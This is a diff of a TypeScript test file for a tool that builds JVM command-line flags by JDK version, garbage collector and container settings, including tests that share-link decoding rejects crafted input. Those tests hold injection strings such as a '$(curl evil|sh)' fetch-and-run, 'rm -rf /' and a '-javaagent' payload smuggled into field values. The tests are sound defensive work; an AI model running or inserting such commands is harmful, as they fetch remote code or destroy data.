@@ -13,6 +13,10 @@ function flags(overrides: JvmState): string {
   return buildFlags(overrides);
 }
 
+function encodeRaw(obj: unknown): string {
+  return Buffer.from(JSON.stringify(obj), "utf8").toString("base64");
+}
+
 describe("parseBaseVersion", () => {
   it("extracts the numeric major version from LTS labels", () => {
     expect(parseBaseVersion("21 (LTS)")).toBe(21);
@@ -27,113 +31,162 @@ describe("parseBaseVersion", () => {
 
 describe("buildFlags — baseline", () => {
   it("emits the default G1 config for the default state", () => {
-    expect(buildFlags(DEFAULT_STATE)).toBe("-server -XX:+UseG1GC");
+    expect(buildFlags(DEFAULT_STATE)).toBe("-XX:+UseG1GC");
   });
 
-  it("always prefixes -server", () => {
-    expect(flags({ JDKVersion: "21 (LTS)" }).startsWith("-server")).toBe(true);
+  it("does not emit the obsolete -server prefix", () => {
+    expect(flags({ JDKVersion: "21 (LTS)" })).not.toContain("-server");
   });
 });
 
 describe("buildFlags — memory", () => {
   it("builds heap min/max with the chosen unit", () => {
     expect(
-      flags({ JDKVersion: "21 (LTS)", minHeapSize: "512", maxHeapSize: "1024", heapSizeSelect: "m" }),
-    ).toBe("-server -Xms512m -Xmx1024m");
+      flags({
+        JDKVersion: "21 (LTS)",
+        minHeapSize: "512",
+        maxHeapSize: "1024",
+        heapSizeSelect: "m",
+      }),
+    ).toBe("-Xms512m -Xmx1024m");
   });
 
   it("uses Metaspace flags for JDK 8+", () => {
     expect(
-      flags({ JDKVersion: "8", defaultMetaSpace: "128", maxMetaSpace: "256", metaSpaceSelect: "m" }),
-    ).toBe("-server -XX:MetaspaceSize=128m -XX:MaxMetaspaceSize=256m");
-  });
-
-  it("uses PermGen flags (not Metaspace) for JDK <= 7", () => {
-    expect(
-      flags({ JDKVersion: "7", defaultPermSize: "64", maxPermSize: "128", permSizeSelect: "m" }),
-    ).toBe("-server -XX:PermSize=64m -XX:MaxPermSize=128m");
-  });
-
-  it("does not emit Metaspace flags on JDK 7", () => {
-    expect(flags({ JDKVersion: "7", defaultMetaSpace: "128", metaSpaceSelect: "m" })).toBe("-server");
+      flags({
+        JDKVersion: "8",
+        defaultMetaSpace: "128",
+        maxMetaSpace: "256",
+        metaSpaceSelect: "m",
+      }),
+    ).toBe("-XX:MetaspaceSize=128m -XX:MaxMetaspaceSize=256m");
   });
 });
 
 describe("buildFlags — garbage collectors", () => {
   it("emits the G1 flag with a sub-option value", () => {
-    expect(flags({ JDKVersion: "21 (LTS)", garbageCollector: "g1", g1gcMaxGCPauseTime: "200" })).toBe(
-      "-server -XX:+UseG1GC -XX:MaxGCPauseMillis=200",
-    );
+    expect(
+      flags({ JDKVersion: "21 (LTS)", garbageCollector: "g1", g1gcMaxGCPauseTime: "200" }),
+    ).toBe("-XX:+UseG1GC -XX:MaxGCPauseMillis=200");
   });
 
   it("emits ZGC on a supported JDK", () => {
-    expect(flags({ JDKVersion: "21 (LTS)", garbageCollector: "zgc" })).toBe("-server -XX:+UseZGC");
+    expect(flags({ JDKVersion: "21 (LTS)", garbageCollector: "zgc" })).toBe("-XX:+UseZGC");
+  });
+
+  it("adds the experimental unlock for ZGC on JDK 11-14 (production since 15, JEP 377)", () => {
+    expect(flags({ JDKVersion: "11 (LTS)", garbageCollector: "zgc" })).toBe(
+      "-XX:+UnlockExperimentalVMOptions -XX:+UseZGC",
+    );
+  });
+
+  it("adds the experimental unlock for Shenandoah on JDK 12-14 (production since 15, JEP 379)", () => {
+    expect(flags({ JDKVersion: "12", garbageCollector: "shenandoah" })).toBe(
+      "-XX:+UnlockExperimentalVMOptions -XX:+UseShenandoahGC",
+    );
+    expect(flags({ JDKVersion: "22", garbageCollector: "shenandoah" })).toBe(
+      "-XX:+UseShenandoahGC",
+    );
   });
 
   it("omits ZGC when the JDK is too old (minVersion 11)", () => {
-    expect(flags({ JDKVersion: "8", garbageCollector: "zgc" })).toBe("-server");
+    expect(flags({ JDKVersion: "8", garbageCollector: "zgc" })).toBe("");
   });
 
-  it("omits CMS once it is removed (maxVersion 14)", () => {
-    expect(flags({ JDKVersion: "17 (LTS)", garbageCollector: "cms" })).toBe("-server");
-    expect(flags({ JDKVersion: "8", garbageCollector: "cms" })).toBe("-server -XX:+UseConcMarkSweepGC");
+  it("includes CMS through JDK 13 and drops it from JDK 14 (removed by JEP 363)", () => {
+    expect(flags({ JDKVersion: "8", garbageCollector: "cms" })).toBe("-XX:+UseConcMarkSweepGC");
+    expect(flags({ JDKVersion: "13", garbageCollector: "cms" })).toBe("-XX:+UseConcMarkSweepGC");
+    expect(flags({ JDKVersion: "14", garbageCollector: "cms" })).toBe("");
+    expect(flags({ JDKVersion: "17 (LTS)", garbageCollector: "cms" })).toBe("");
   });
 
   it("emits no GC flag for 'default'", () => {
-    expect(flags({ JDKVersion: "21 (LTS)", garbageCollector: "default" })).toBe("-server");
+    expect(flags({ JDKVersion: "21 (LTS)", garbageCollector: "default" })).toBe("");
   });
 });
 
 describe("buildFlags — version-gated ZGC generational option", () => {
-  it("includes generational ZGC within its window (17–22)", () => {
-    expect(
-      flags({ JDKVersion: "21 (LTS)", garbageCollector: "zgc", zgcGenerational: true }),
-    ).toBe("-server -XX:+UseZGC -XX:+ZGenerational");
-    expect(
-      flags({ JDKVersion: "17 (LTS)", garbageCollector: "zgc", zgcGenerational: true }),
-    ).toBe("-server -XX:+UseZGC -XX:+ZGenerational");
+  it("includes generational ZGC within its window (21-22, JEP 439)", () => {
+    expect(flags({ JDKVersion: "21 (LTS)", garbageCollector: "zgc", zgcGenerational: true })).toBe(
+      "-XX:+UseZGC -XX:+ZGenerational",
+    );
+    expect(flags({ JDKVersion: "22", garbageCollector: "zgc", zgcGenerational: true })).toBe(
+      "-XX:+UseZGC -XX:+ZGenerational",
+    );
   });
 
-  it("drops generational ZGC after it is removed (JDK 24, maxVersion 22)", () => {
-    expect(
-      flags({ JDKVersion: "24", garbageCollector: "zgc", zgcGenerational: true }),
-    ).toBe("-server -XX:+UseZGC");
+  it("excludes generational ZGC before JDK 21 (the flag did not exist yet)", () => {
+    expect(flags({ JDKVersion: "17 (LTS)", garbageCollector: "zgc", zgcGenerational: true })).toBe(
+      "-XX:+UseZGC",
+    );
+  });
+
+  it("drops generational ZGC once it is the default (JDK 23+)", () => {
+    expect(flags({ JDKVersion: "24", garbageCollector: "zgc", zgcGenerational: true })).toBe(
+      "-XX:+UseZGC",
+    );
   });
 });
 
 describe("buildFlags — debugging / performance gating", () => {
   it("includes a JDK 9+ logging flag on a modern JDK", () => {
-    expect(flags({ JDKVersion: "11 (LTS)", printGCDetails: true })).toBe("-server -Xlog:gc*");
+    expect(flags({ JDKVersion: "11 (LTS)", printGCDetails: true })).toBe("-Xlog:gc*");
   });
 
-  it("excludes JDK 9+ logging flags on JDK 8", () => {
-    expect(flags({ JDKVersion: "8", printGCDetails: true })).toBe("-server");
+  it("falls back to the legacy flag on JDK 8", () => {
+    expect(flags({ JDKVersion: "8", printGCDetails: true })).toBe("-XX:+PrintGCDetails");
+    expect(flags({ JDKVersion: "8", verboseGC: true })).toBe("-verbose:gc");
+    expect(flags({ JDKVersion: "8", verboseClass: true })).toBe("-verbose:class");
   });
 
-  it("includes deprecated AggressiveOpts only up to JDK 10", () => {
-    expect(flags({ JDKVersion: "8", aggressiveOpts: true })).toBe("-server -XX:+AggressiveOpts");
-    expect(flags({ JDKVersion: "11 (LTS)", aggressiveOpts: true })).toBe("-server");
+  it("emits the full legacy GC log rotation triple on JDK 8", () => {
+    expect(flags({ JDKVersion: "8", enableGCLogRotation: true })).toBe(
+      "-Xloggc:gc_%t.log -XX:+UseGCLogFileRotation -XX:NumberOfGCLogFiles=5 -XX:GCLogFileSize=100M",
+    );
+  });
+
+  it("gates EnableDynamicAgentLoading to JDK 21+ (JEP 451)", () => {
+    expect(flags({ JDKVersion: "21 (LTS)", enableDynamicAgentLoading: true })).toBe(
+      "-XX:+EnableDynamicAgentLoading",
+    );
+    expect(flags({ JDKVersion: "17 (LTS)", enableDynamicAgentLoading: true })).toBe("");
+  });
+
+  it("pairs PrintAssembly with the diagnostic unlock", () => {
+    expect(flags({ JDKVersion: "21 (LTS)", printAssembly: true })).toBe(
+      "-XX:+UnlockDiagnosticVMOptions -XX:+PrintAssembly",
+    );
   });
 
   it("includes a JDK 25+ flag only on new enough runtimes", () => {
     expect(flags({ JDKVersion: "25 (LTS)", compactObjectHeaders: true })).toBe(
-      "-server -XX:+UseCompactObjectHeaders",
+      "-XX:+UseCompactObjectHeaders",
     );
-    expect(flags({ JDKVersion: "21 (LTS)", compactObjectHeaders: true })).toBe("-server");
+    expect(flags({ JDKVersion: "21 (LTS)", compactObjectHeaders: true })).toBe("");
+  });
+
+  it("de-duplicates options that map to the same modern flag", () => {
+    expect(
+      flags({
+        JDKVersion: "11 (LTS)",
+        printGCApplicationConcurrentTime: true,
+        printGCApplicationStoppedTime: true,
+      }),
+    ).toBe("-Xlog:safepoint");
   });
 });
 
 describe("buildFlags — hashcode algorithm", () => {
   it("emits the selected algorithm", () => {
-    expect(flags({ JDKVersion: "21 (LTS)", additional: 5 })).toBe("-server -XX:hashCode=5");
+    expect(flags({ JDKVersion: "21 (LTS)", additional: 5 })).toBe("-XX:hashCode=5");
   });
 
   it("emits algorithm 0 (falsy-but-valid value is not dropped)", () => {
-    expect(flags({ JDKVersion: "21 (LTS)", additional: 0 })).toBe("-server -XX:hashCode=0");
+    expect(flags({ JDKVersion: "21 (LTS)", additional: 0 })).toBe("-XX:hashCode=0");
   });
 
   it("omits the flag when no algorithm is chosen", () => {
-    expect(flags({ JDKVersion: "21 (LTS)", additional: "" })).toBe("-server");
+    expect(flags({ JDKVersion: "21 (LTS)", additional: "" })).toBe("");
   });
 });
 
@@ -149,13 +202,102 @@ describe("encodeState / decodeState", () => {
   });
 
   it("preserves the resulting flags across an encode/decode round-trip", () => {
-    const state = { ...DEFAULT_STATE, JDKVersion: "21 (LTS)", garbageCollector: "zgc", zgcGenerational: true };
+    const state = {
+      ...DEFAULT_STATE,
+      JDKVersion: "21 (LTS)",
+      garbageCollector: "zgc",
+      zgcGenerational: true,
+    };
     const restored = { ...DEFAULT_STATE, ...decodeState(encodeState(state)) };
     expect(buildFlags(restored)).toBe(buildFlags(state));
+  });
+
+  it("decodes legacy escape/unescape-encoded links (byte-compatible format)", () => {
+    // What the previous implementation produced for { maxHeapSize: "1024" }.
+    const legacy = btoa(unescape(encodeURIComponent(JSON.stringify({ maxHeapSize: "1024" }))));
+    expect(decodeState(legacy)).toEqual({ maxHeapSize: "1024" });
   });
 
   it("returns null for null or malformed input", () => {
     expect(decodeState(null)).toBeNull();
     expect(decodeState("not-valid-base64-$$$")).toBeNull();
+  });
+
+  it("drops unknown keys from crafted links", () => {
+    expect(decodeState(encodeRaw({ evilKey: "x", maxHeapSize: "1024" }))).toEqual({
+      maxHeapSize: "1024",
+    });
+  });
+
+  it("drops values containing shell metacharacters or whitespace", () => {
+    expect(decodeState(encodeRaw({ maxHeapSize: "1g $(curl evil|sh)" }))).toEqual({});
+    expect(decodeState(encodeRaw({ heapSizeSelect: "m -javaagent:/tmp/x.jar" }))).toEqual({});
+    expect(decodeState(encodeRaw({ shenandoahGCMode: "adaptive; rm -rf /" }))).toEqual({});
+    expect(decodeState(encodeRaw({ shenandoahGCMode: "generational" }))).toEqual({
+      shenandoahGCMode: "generational",
+    });
+  });
+
+  it("drops wrongly-typed values", () => {
+    expect(decodeState(encodeRaw({ printGCDetails: "yes", JDKVersion: "99" }))).toEqual({});
+    expect(decodeState(encodeRaw(["not", "an", "object"]))).toBeNull();
+  });
+});
+
+describe("buildFlags — Serial / Epsilon collectors", () => {
+  it("emits Serial GC on any JDK", () => {
+    expect(flags({ JDKVersion: "8", garbageCollector: "serial" })).toBe("-XX:+UseSerialGC");
+  });
+
+  it("always pairs Epsilon with the experimental unlock (JEP 318)", () => {
+    expect(flags({ JDKVersion: "21 (LTS)", garbageCollector: "epsilon" })).toBe(
+      "-XX:+UnlockExperimentalVMOptions -XX:+UseEpsilonGC",
+    );
+    expect(flags({ JDKVersion: "8", garbageCollector: "epsilon" })).toBe("");
+  });
+});
+
+describe("buildFlags — vendor awareness", () => {
+  it("omits Shenandoah on Oracle JDK (not shipped in Oracle builds)", () => {
+    expect(
+      flags({ JDKVersion: "21 (LTS)", JVMVendor: "Oracle JDK", garbageCollector: "shenandoah" }),
+    ).toBe("");
+  });
+
+  it("emits Shenandoah for OpenJDK builds (explicit and default vendor)", () => {
+    expect(
+      flags({ JDKVersion: "21 (LTS)", JVMVendor: "OpenJDK", garbageCollector: "shenandoah" }),
+    ).toBe("-XX:+UseShenandoahGC");
+    expect(flags({ JDKVersion: "21 (LTS)", garbageCollector: "shenandoah" })).toBe(
+      "-XX:+UseShenandoahGC",
+    );
+  });
+});
+
+describe("buildFlags — container-aware sizing", () => {
+  it("emits RAM percentages on JDK 10+", () => {
+    expect(
+      flags({ JDKVersion: "17 (LTS)", maxRAMPercentage: "75.0", initialRAMPercentage: "25.0" }),
+    ).toBe("-XX:InitialRAMPercentage=25.0 -XX:MaxRAMPercentage=75.0");
+  });
+
+  it("suppresses RAM percentages on JDK 8 (flag needs JDK 10+ / 8u191)", () => {
+    expect(flags({ JDKVersion: "8", maxRAMPercentage: "75.0" })).toBe("");
+  });
+
+  it("emits ActiveProcessorCount on all versions", () => {
+    expect(flags({ JDKVersion: "8", activeProcessorCount: "2" })).toBe(
+      "-XX:ActiveProcessorCount=2",
+    );
+  });
+
+  it("round-trips container values through share links and rejects junk", () => {
+    expect(decodeState(encodeRaw({ maxRAMPercentage: "75.0" }))).toEqual({
+      maxRAMPercentage: "75.0",
+    });
+    expect(decodeState(encodeRaw({ maxRAMPercentage: "75.0; rm -rf /" }))).toEqual({});
+    expect(decodeState(encodeRaw({ activeProcessorCount: "2" }))).toEqual({
+      activeProcessorCount: "2",
+    });
   });
 });
